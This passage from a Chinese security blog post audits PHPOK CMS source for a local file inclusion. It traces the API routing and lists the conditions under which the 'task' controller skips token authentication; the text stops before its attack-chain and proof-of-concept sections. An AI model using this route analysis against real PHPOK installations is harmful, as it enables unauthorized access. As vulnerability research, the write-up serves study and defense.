@@ -1,0 +1,562 @@
+  <!DOCTYPE html>
+  <html lang="zh-CN"  
+      data-theme-mode="auto"
+  >
+  <head>
+  <meta charset="utf-8">
+  
+  
+  
+  <script>window.REIMU_CONFIG = {};window.REIMU_CONFIG.icon_font = '4552607_a0oqhord1y';window.REIMU_CONFIG.clipboard_tips = {"success":{"zh-CN":"复制成功 (*^▽^*)"},"fail":{"zh-CN":"复制失败 (ﾟ⊿ﾟ)ﾂ"},"copyright":{"enable":false,"count":50,"license_type":"by-nc-sa"}};window.REIMU_CONFIG.clipboard_tips.copyright.content = '本博客所有文章除特别声明外，均采用 BY-NC-SA 许可协议。转载请注明出处！';window.REIMU_CONFIG.code_block = {"expand":true};window.REIMU_CONFIG.base = 'https://suc2es2.github.io';</script>
+  <title>
+    PHPOK CMS | 雾島风起時
+  </title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="preload" as="style" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap"><link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic|Noto Serif SC:400,400italic,700,700italic&display=swap" media="print" onload="this.media='all'">
+    <link rel="preload" href="//at.alicdn.com/t/c/font_4552607_a0oqhord1y.woff2" as="font" type="font/woff2" crossorigin="anonymous">
+    
+<link rel="stylesheet" href="/css/loader.css">
+
+    <meta name="description" content="PHPOK CMSPHPOK CMS（又称 OK 系统）是国内一款以 “高度自定义” 为卖点的开源企业建站 CMS，由深圳锟铻科技有限公司（前身 PHPOK 工作室）开发，采用 PHP + MySQL 技术栈。 官方仓库托管于 GitHub（qinggan&#x2F;phpok）与 Gitee（phpok&#x2F;phpok），早期采用 LGPL 协议开源，近年的 GitHub 仓库已切换为 M">
+<meta property="og:type" content="article">
+<meta property="og:title" content="PHPOK CMS">
+<meta property="og:url" content="https://suc2es2.github.io/2026/04/14/%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1-PHPOK/index.html">
+<meta property="og:site_name" content="雾島风起時">
+<meta property="og:description" content="PHPOK CMSPHPOK CMS（又称 OK 系统）是国内一款以 “高度自定义” 为卖点的开源企业建站 CMS，由深圳锟铻科技有限公司（前身 PHPOK 工作室）开发，采用 PHP + MySQL 技术栈。 官方仓库托管于 GitHub（qinggan&#x2F;phpok）与 Gitee（phpok&#x2F;phpok），早期采用 LGPL 协议开源，近年的 GitHub 仓库已切换为 M">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://pic1.imgdb.cn/i/0359xJyDBdmqcmVPeNCAWn.png">
+<meta property="article:published_time" content="2026-04-14T05:18:00.000Z">
+<meta property="article:modified_time" content="2026-12-06T11:24:10.907Z">
+<meta property="article:author" content="ALL">
+<meta property="article:tag" content="PHP">
+<meta property="article:tag" content="代码审计">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://pic1.imgdb.cn/i/0359xJyDBdmqcmVPeNCAWn.png">
+    <link rel="alternate" href="/atom.xml" title="雾島风起時" type="application/atom+xml">
+    <link rel="shortcut icon" href="/images/favicon.ico">
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  <link rel="preload" as="style" onload="this.onload=null;this.rel='stylesheet'" href="https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.css" integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei+Zx/1oA/0l8ysE" crossorigin="anonymous">
+    
+<script src="https://npm.webcache.cn/pace-js@1.2.4/pace.min.js" integrity="sha384-k6YtvFUEIuEFBdrLKJ3YAUbBki333tj1CSUisai5Cswsg9wcLNaPzsTHDswp4Az8" crossorigin="anonymous"></script>
+
+    
+<link rel="stylesheet" href="https://npm.webcache.cn/@reimujs/aos@0.1.2/dist/aos.css" integrity="sha384-GMRP93c6Hkz9JVKGAuRR3nTS7M07RwPgTFenXiosjq2VbVgvdDNcz1g6Mkj8AONa" crossorigin="anonymous">
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+      <div id='loader'>
+    <div class="loading-left-bg loading-bg"></div>
+    <div class="loading-right-bg loading-bg"></div>
+    <div class="spinner-box">
+      <div class="loading-taichi rotate">
+          <svg width="150" height="150" viewBox="0 0 1024 1024" class="icon" version="1.1" xmlns="https://www.w3.org/2000/svg" shape-rendering="geometricPrecision">
+            <path d="M303.5 432A80 80 0 0 1 291.5 592A80 80 0 0 1 303.5 432z" fill="var(--red-1, #ff5252)" />
+            <path d="M512 65A447 447 0 0 1 512 959L512 929A417 417 0 0 0 512 95A417 417 0 0 0 512 929L512 959A447 447 0 0 1 512 65z 
+           M512 95A417 417 0 0 1 929 512A208.5 208.5 0 0 1 720.5 720.5L720.5 592A80 80 0 0 0 720.5 432A80 80 0 0 0 720.5 592L720.5 720.5A208.5 208.5 0 0 1 512 512A208.5 208.5 0 0 0 303.5 303.5A208.5 208.5 0 0 0 95 512A417 417 0 0 1 512 95z" fill="var(--red-1, #ff5252)" />
+          </svg>
+      </div>
+      <div class="loading-word">少女祈祷中...</div>
+    </div>
+  </div>
+  <script>
+    var time = null;
+    var loaderEl = document.getElementById('loader');
+    var startLoading = () => {
+      time = Date.now();
+      loaderEl.classList.remove("loading");
+    }
+    var hideLoader = () => {
+      document.body.style.overflow = 'auto';
+      loader.classList.add('loading');
+    };
+
+    var endLoading = () => {
+      if (!time) {
+        hideLoader();
+      } else {
+        if (Date.now() - time > 500) {
+          time = null;
+          hideLoader();
+        } else {
+          setTimeout(endLoading, 500 - (Date.now() - time));
+          time = null;
+        }
+      }
+    }
+    window.addEventListener('DOMContentLoaded', endLoading);
+    loaderEl.addEventListener('click', endLoading);
+  </script>
+<div id="copy-tooltip"></div>
+<div id="heatmap-tooltip"></div>
+
+
+    <div id="container">
+      <div id="wrap">
+        <div id="header-nav">
+  <nav id="main-nav" aria-label="Primary navigation">
+        <a class="main-nav-link-wrap" href="/">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">首页</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/archives">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">归档</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/about">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">关于</span>
+        </a>
+        <a class="main-nav-link-wrap" href="/friend">
+            <div class="main-nav-icon icon rotate">
+                &#xe62b;
+            </div>
+          <span class="main-nav-link">友链</span>
+        </a>
+    <a id="main-nav-toggle" class="nav-icon" aria-label="Toggle navigation" role="button"></a>
+  </nav>
+  <nav id="sub-nav" aria-label="Secondary navigation">
+      <a id="nav-rss-link" class="nav-icon" href="/atom.xml" title="RSS 订阅" aria-label="RSS 订阅" target="_blank"></a>
+  </nav>
+</div>
+<header id="header" aria-label="Site header">
+        <picture>
+        </picture>
+          <img  fetchpriority="high" src="/images/banner.webp" alt="PHPOK CMS">
+  <div id="header-outer">
+    <div id="header-title">
+          <span id="logo">
+            <h1 data-aos="slide-up">PHPOK CMS</h1>
+          </span>
+        <h2 id="subtitle-wrap" data-aos="slide-down">
+        </h2>
+    </div>
+  </div>
+</header>
+
+        <div id="content" aria-label="Page content"  class="sidebar-right" >
+          <aside id="sidebar" aria-label="Sidebar">
+  <div class="sidebar-wrapper-container sticky">
+  <div class="sidebar-wrapper">
+    <div class="sidebar-wrap" data-aos="fade-up">
+          <div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class" >
+    <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#PHPOK-CMS"><span class="toc-number">1.</span> <span class="toc-text">PHPOK CMS</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9C%AC%E5%9C%B0%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB"><span class="toc-number">1.1.</span> <span class="toc-text">本地文件包含</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%AE%A1%E5%88%92%E4%BB%BB%E5%8A%A1"><span class="toc-number">1.1.1.</span> <span class="toc-text">计划任务</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%85%A5%E5%8F%A3%EF%BC%9Aapi-php"><span class="toc-number">1.1.1.1.</span> <span class="toc-text">入口：api.php</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E8%A3%85%E9%85%8D%E7%82%B9%EF%BC%9Ainit-php"><span class="toc-number">1.1.1.2.</span> <span class="toc-text">装配点：init.php</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#action-%E2%86%92-action-api"><span class="toc-number">1.1.1.3.</span> <span class="toc-text">action() → action_api()</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#action-%E2%86%92-action-phpok4"><span class="toc-number">1.1.1.4.</span> <span class="toc-text">_action() → _action_phpok4()</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%9E%84%E9%80%A0%E5%87%BD%E6%95%B0-%E2%86%92-init-authorization"><span class="toc-number">1.1.1.5.</span> <span class="toc-text">构造函数 → init_authorization()</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#sink%EF%BC%9Aexec-f"><span class="toc-number">1.1.1.6.</span> <span class="toc-text">sink：exec_f()</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E9%93%BE"><span class="toc-number">1.1.1.7.</span> <span class="toc-text">攻击链</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#POC"><span class="toc-number">1.1.1.8.</span> <span class="toc-text">POC</span></a></li></ol></li></ol></li></ol></li></ol>
+</div>
+</div>
+          <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img data-src="/avatar/avatar.webp" data-sizes="auto" alt="ALL" class="lazyload">
+  <div class="sidebar-author-name">ALL</div>
+  <div class="sidebar-description">雾島风起時の日常</div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div>
+    <div class="sidebar-state-number">316</div>
+  </div>
+  <div class="sidebar-state-category">
+    <div>分类</div>
+    <div class="sidebar-state-number">23</div>
+  </div>
+  <div class="sidebar-state-tag">
+    <div>标签</div>
+    <div class="sidebar-state-number">210</div>
+  </div>
+</div>
+<div class="sidebar-social" >
+    <div class="icon-github sidebar-social-icon">
+      <a href=https://github.com/duckpigdog itemprop="url" target="_blank" aria-label="github" rel="noopener nofollow noreferrer"></a>
+    </div>
+    <div class="icon-bilibili sidebar-social-icon">
+      <a href=https://space.bilibili.com/1337537884?spm_id_from=333.1007.0.0 itemprop="url" target="_blank" aria-label="bilibili" rel="noopener nofollow noreferrer"></a>
+    </div>
+</div>
+<div class="sidebar-menu">
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/" aria-label="首页"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">首页</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/archives" aria-label="归档"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">归档</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/about" aria-label="关于"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">关于</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/friend" aria-label="友链"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">友链</div>
+      </div>
+</div>
+</div>
+          <div class="sidebar-btn-wrapper" style="position:static">
+            <div class="sidebar-toc-btn current"></div>
+            <div class="sidebar-common-btn"></div>
+          </div>
+    </div>
+  </div>
+  <div class="sidebar-widget">
+  </div>
+  </div>
+</aside>
+
+          <section id="main" aria-label="Main content"><article id="post-代码审计-PHPOK" class="h-entry article" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-inner" data-aos="fade-up">
+    <div class="article-meta">
+      <div class="article-date">
+  <span class="article-date-link icon-calendar" data-aos="zoom-in">
+    <time datetime="2026-04-14T05:18:00.000Z" itemprop="datePublished">2026-04-14</time>
+    <time style="display: none;" id="post-update-time">2026-12-06</time>
+  </span>
+</div>
+
+    </div>
+    
+    <div class="hr-line"></div>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+        <h1 id="PHPOK-CMS"><a href="#PHPOK-CMS" class="headerlink" title="PHPOK CMS"></a>PHPOK CMS</h1><p>PHPOK CMS（又称 OK 系统）是国内一款以 “高度自定义” 为卖点的开源企业建站 CMS，由深圳锟铻科技有限公司（前身 PHPOK 工作室）开发，采用 PHP + MySQL 技术栈。 官方仓库托管于 GitHub（qinggan&#x2F;phpok）与 Gitee（phpok&#x2F;phpok），早期采用 LGPL 协议开源，近年的 GitHub 仓库已切换为 MIT 协议</p>
+<h2 id="本地文件包含"><a href="#本地文件包含" class="headerlink" title="本地文件包含"></a>本地文件包含</h2><h3 id="计划任务"><a href="#计划任务" class="headerlink" title="计划任务"></a>计划任务</h3><h4 id="入口：api-php"><a href="#入口：api-php" class="headerlink" title="入口：api.php"></a>入口：<code>api.php</code></h4><p>这是典型的 PHP 框架入口文件写法</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 标记框架运行状态，防止其他文件被单独直接访问（入口标识）</span></span><br><span class="line"><span class="title function_ invoke__">define</span>(<span class="string">&quot;PHPOK_SET&quot;</span>,<span class="literal">true</span>);   <span class="comment">// 14</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 定义当前应用 ID 为 &quot;api&quot;（API 接口模块）</span></span><br><span class="line"><span class="title function_ invoke__">define</span>(<span class="string">&quot;APP_ID&quot;</span>,<span class="string">&quot;api&quot;</span>);     <span class="comment">// 19</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 定义项目根目录：取当前文件所在目录，把 Windows 反斜杠替换为正斜杠，并补上结尾 &quot;/&quot;</span></span><br><span class="line"><span class="title function_ invoke__">define</span>(<span class="string">&quot;ROOT&quot;</span>,<span class="title function_ invoke__">str_replace</span>(<span class="string">&quot;\\&quot;</span>,<span class="string">&quot;/&quot;</span>,<span class="title function_ invoke__">dirname</span>(<span class="keyword">__FILE__</span>)).<span class="string">&quot;/&quot;</span>);  <span class="comment">// 24</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 标记当前请求为 AJAX 环境（后续认证分支会依据此常量判断是否走 AJAX 验证流程）</span></span><br><span class="line"><span class="title function_ invoke__">define</span>(<span class="string">&#x27;IS_AJAX&#x27;</span>,<span class="literal">true</span>);     <span class="comment">// 74</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 加载框架核心初始化文件，完成框架启动（路由、配置、自动加载等）</span></span><br><span class="line"><span class="keyword">require</span>(FRAMEWORK.<span class="string">&#x27;init.php&#x27;</span>);  <span class="comment">// 79</span></span><br></pre></td></tr></table></figure>
+
+<p><code>IS_AJAX</code> 是常量，不是请求头，所以 <code>api</code> 入口下 <code>is_ajax</code> 恒为 true</p>
+<h4 id="装配点：init-php"><a href="#装配点：init-php" class="headerlink" title="装配点：init.php"></a>装配点：<code>init.php</code></h4><p><code>_init_phpok</code> 是框架的核心启动类，构造时完成配置加载、目录解析（<code>dir_phpok</code> 即框架目录）、常量定义等</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 实例化框架核心初始化类，传入 $is_cmd（是否命令行模式运行）</span></span><br><span class="line"><span class="variable">$app</span> = <span class="keyword">new</span> <span class="title function_ invoke__">_init_phpok</span>(<span class="variable">$is_cmd</span>);   <span class="comment">// 225</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 引入全局辅助函数库（各种通用 function，如字符串/数组处理等）</span></span><br><span class="line"><span class="keyword">include_once</span>(<span class="variable">$app</span>-&gt;dir_phpok.<span class="string">&quot;phpok_helper.php&quot;</span>);</span><br><span class="line"></span><br><span class="line"><span class="comment">// ... （中间为其他加载/配置逻辑）</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 启动框架调度：内部读取路由参数，实例化对应控制器并执行方法</span></span><br><span class="line"><span class="variable">$app</span>-&gt;<span class="title function_ invoke__">action</span>();                    <span class="comment">// 236</span></span><br></pre></td></tr></table></figure>
+
+<p>没有路由中间件、没有统一鉴权钩子，认证责任全部下沉到各控制器构造函数</p>
+<h4 id="action-→-action-api"><a href="#action-→-action-api" class="headerlink" title="action() → action_api()"></a><code>action()</code> → <code>action_api()</code></h4><p>这两行是典型的 MVC 路由分发逻辑：分别解析出要实例化的控制器（<code>$ctrl</code>）和要调用的方法（<code>$func</code>）</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 如果当前应用是 API 模块，则走专用的 API 调度器（action_api 内部自行解析参数并输出 JSON），执行完直接 exit 终止</span></span><br><span class="line"><span class="keyword">if</span>(<span class="variable language_">$this</span>-&gt;app_id == <span class="string">&#x27;api&#x27;</span>)&#123; <span class="variable language_">$this</span>-&gt;<span class="title function_ invoke__">action_api</span>(); <span class="keyword">exit</span>; &#125;   <span class="comment">// 1641-1643</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 从请求中获取控制器名称（参数键名由配置 ctrl_id 决定，未传时默认为 &quot;system&quot;）</span></span><br><span class="line"><span class="variable">$ctrl</span> = <span class="variable language_">$this</span>-&gt;<span class="title function_ invoke__">get</span>(<span class="variable">$this</span>-&gt;config[<span class="string">&quot;ctrl_id&quot;</span>],<span class="string">&quot;system&quot;</span>);  <span class="comment">// 1653，c</span></span><br><span class="line"><span class="variable">$func</span> = <span class="variable language_">$this</span>-&gt;<span class="title function_ invoke__">get</span>(<span class="variable">$this</span>-&gt;config[<span class="string">&quot;func_id&quot;</span>],<span class="string">&quot;system&quot;</span>);  <span class="comment">// 1657，f</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 核心调度：根据 $ctrl/$func 实例化 ctrl_控制器名 类并调用对应方法，完成本次请求</span></span><br><span class="line"><span class="variable language_">$this</span>-&gt;<span class="title function_ invoke__">_action</span>(<span class="variable">$ctrl</span>,<span class="variable">$func</span>);                            <span class="comment">// 1661</span></span><br></pre></td></tr></table></figure>
+
+<p><code>ctrl_id=c</code>、<code>func_id=f</code> 来自 <code>_config/global.ini.php:18/21</code></p>
+<p><code>system</code> 规则 <code>^[a-zA-Z][a-z0-9A-Z\_\-]+$</code> 只约束控制器名，和后面的 <code>file</code> 参数无关</p>
+<h4 id="action-→-action-phpok4"><a href="#action-→-action-phpok4" class="headerlink" title="_action() → _action_phpok4()"></a><code>_action()</code> → <code>_action_phpok4()</code></h4><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 拼接控制器文件路径：应用目录/控制器名/当前应用 ID.control.php</span></span><br><span class="line"><span class="comment">// 例如：dir_app/system/api.control.php（app 目录下、system 控制器、api 应用的控制器文件）</span></span><br><span class="line"><span class="variable">$appfile</span> = <span class="variable language_">$this</span>-&gt;dir_app.<span class="variable">$ctrl</span>.<span class="string">&#x27;/&#x27;</span>.<span class="variable language_">$this</span>-&gt;app_id.<span class="string">&#x27;.control.php&#x27;</span>;  <span class="comment">// 1957</span></span><br><span class="line">...</span><br><span class="line"></span><br><span class="line"><span class="comment">// 执行 phpok4 版格式的调度：实例化 ctrl_应用ID_控制器名 类并调用 $func 方法</span></span><br><span class="line"><span class="variable language_">$this</span>-&gt;<span class="title function_ invoke__">_action_phpok4</span>(<span class="variable">$ctrl</span>,<span class="variable">$func</span>);                                <span class="comment">// 1964</span></span><br></pre></td></tr></table></figure>
+
+<p>这是 <code>_action_phpok4()</code> 的核心流程，与前面 <code>action()</code> 的 API 分支衔接：定位文件 → <code>include</code> → 拼类名 → 实例化 → 拼 <code>_f</code> 后缀 → 调方法</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 拼接控制器类文件路径：框架目录/当前应用/控制器名_control.php</span></span><br><span class="line"><span class="comment">// 例如 $ctrl = &quot;task&quot; → framework/api/task_control.php</span></span><br><span class="line"><span class="variable">$control_file</span> = <span class="variable">$dir_root</span>.<span class="variable">$ctrl</span>.<span class="string">&#x27;_control.php&#x27;</span>;  <span class="comment">// 1977</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 加载该控制器类文件（类定义文件，含 task_control 类）</span></span><br><span class="line"><span class="keyword">include</span>(<span class="variable">$control_file</span>);                          <span class="comment">// 1978</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 拼接类名：控制器名 + &quot;_control&quot;（与文件内定义的类名一致）</span></span><br><span class="line"><span class="variable">$app_name</span> = <span class="variable">$ctrl</span>.<span class="string">&quot;_control&quot;</span>;                    <span class="comment">// 1980</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 先把控制器名存入框架属性（供构造函数/后续逻辑读取）</span></span><br><span class="line"><span class="variable language_">$this</span>-&gt;ctrl = <span class="variable">$ctrl</span>;                             <span class="comment">// 1981 ← 先赋值</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 同样先存入方法名</span></span><br><span class="line"><span class="variable language_">$this</span>-&gt;func = <span class="variable">$func</span>;                             <span class="comment">// 1982</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 再实例化控制器类（变量类名；构造函数里可读到上面两个属性）</span></span><br><span class="line"><span class="variable">$cls</span> = <span class="keyword">new</span> <span class="variable">$app_name</span>();                          <span class="comment">// 1983 ← 后实例化</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 拼接最终要调用的方法名：方法名 + &quot;_f&quot; 后缀（可被路由调用的方法统一以 _f 结尾）</span></span><br><span class="line"><span class="variable">$func_name</span> = <span class="variable">$func</span>.<span class="string">&quot;_f&quot;</span>;                         <span class="comment">// 1984</span></span><br><span class="line">...</span><br><span class="line"><span class="comment">// 动态调用：$cls-&gt;$func_name() 即执行 控制器类中的 xxx_f 方法，完成本次请求</span></span><br><span class="line"><span class="variable">$cls</span>-&gt;<span class="variable">$func_name</span>();                              <span class="comment">// 2001</span></span><br></pre></td></tr></table></figure>
+
+<p><code>$this-&gt;ctrl</code> 在实例化之前就设好了，所以构造函数里的 <code>init_authorization()</code> 能读到 <code>ctrl=task</code>，白名单判断才成立</p>
+<h4 id="构造函数-→-init-authorization"><a href="#构造函数-→-init-authorization" class="headerlink" title="构造函数 → init_authorization()"></a>构造函数 → <code>init_authorization()</code></h4><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// task 控制器类：继承框架基础控制器 phpok_control，获得框架通用能力</span></span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">task_control</span> <span class="keyword">extends</span> <span class="title">phpok_control</span> </span>&#123;</span><br><span class="line"></span><br><span class="line">    <span class="comment">// 构造函数：调用父类构造（即 phpok_control 的初始化，完成配置读取、鉴权、模板等初始化）</span></span><br><span class="line">    <span class="comment">// 注意：phpok_control 的构造函数名叫 control()（老式 PHP4 风格命名），所以用 parent::control() 调用</span></span><br><span class="line">    <span class="keyword">public</span> <span class="function"><span class="keyword">function</span> <span class="title">__construct</span>(<span class="params"></span>)</span>&#123; <span class="built_in">parent</span>::<span class="title function_ invoke__">control</span>(); &#125;   <span class="comment">// 13-16</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>这段是 <code>init_authorization()</code> 的豁免判断部分（即前面构造函数里 <code>$this-&gt;init_authorization()</code> 调用的本体）。梳理后有 4 条“跳过令牌校验”的路径：</p>
+<ul>
+<li><p><code>app_id == &#39;admin&#39;</code>（后台应用）</p>
+</li>
+<li><p><code>!$this-&gt;is_ajax</code>（非 AJAX 请求）</p>
+</li>
+<li><p><code>!$this-&gt;config[&#39;api_auth&#39;]</code>（鉴权配置关闭）</p>
+</li>
+<li><p>控制器命中 <code>$not_auth</code> 白名单</p>
+</li>
+</ul>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 若 $id 为空（请求未携带用户/令牌标识），走默认分支：</span></span><br><span class="line"><span class="comment">// 1. parent::__construct() 完成父类基础初始化</span></span><br><span class="line"><span class="comment">// 2. init_authorization() 初始化 API 授权校验</span></span><br><span class="line"><span class="comment">// 3. return true 直接结束本构造函数，跳过其后针对&quot;带 id&quot;场景的逻辑</span></span><br><span class="line"><span class="keyword">if</span>(!<span class="variable">$id</span>)&#123; <span class="built_in">parent</span>::<span class="title function_ invoke__">__construct</span>(); <span class="variable language_">$this</span>-&gt;<span class="title function_ invoke__">init_authorization</span>(); <span class="keyword">return</span> <span class="literal">true</span>; &#125;  <span class="comment">// 124-127</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 鉴权豁免判断：满足任一条件即提前返回，不再进入后面的令牌校验流程</span></span><br><span class="line"><span class="comment">// ① app_id 为 admin：后台应用走独立的会话鉴权，不走 API Token 校验</span></span><br><span class="line"><span class="comment">// ② 非 AJAX（is_ajax 为假）：普通 Web 流程，交给其他环节鉴权</span></span><br><span class="line"><span class="comment">// ③ 全局配置 api_auth 未开启：API 鉴权功能被整体关闭</span></span><br><span class="line"><span class="keyword">if</span>(<span class="variable language_">$this</span>-&gt;app_id == <span class="string">&#x27;admin&#x27;</span> || !<span class="variable language_">$this</span>-&gt;is_ajax || !<span class="variable language_">$this</span>-&gt;config[<span class="string">&#x27;api_auth&#x27;</span>])&#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">false</span>;                                    <span class="comment">// 163-165</span></span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 免鉴权控制器白名单：名单内的控制器不做令牌校验 ← task 在列</span></span><br><span class="line"><span class="variable">$not_auth</span> = <span class="keyword">array</span>(...,<span class="string">&#x27;task&#x27;</span>,...);                   <span class="comment">// 166</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 当前控制器名命中白名单 → 直接放行，同样跳过后续 Token 校验</span></span><br><span class="line"><span class="keyword">if</span>(<span class="title function_ invoke__">in_array</span>(<span class="variable">$this</span>-&gt;ctrl,<span class="variable">$not_auth</span>))&#123; <span class="keyword">return</span> <span class="literal">true</span>; &#125;  <span class="comment">// 167-169</span></span><br><span class="line"><span class="comment">// 注：170 行之后才是真正的令牌校验逻辑，只对白名单以外的控制器生效</span></span><br></pre></td></tr></table></figure>
+
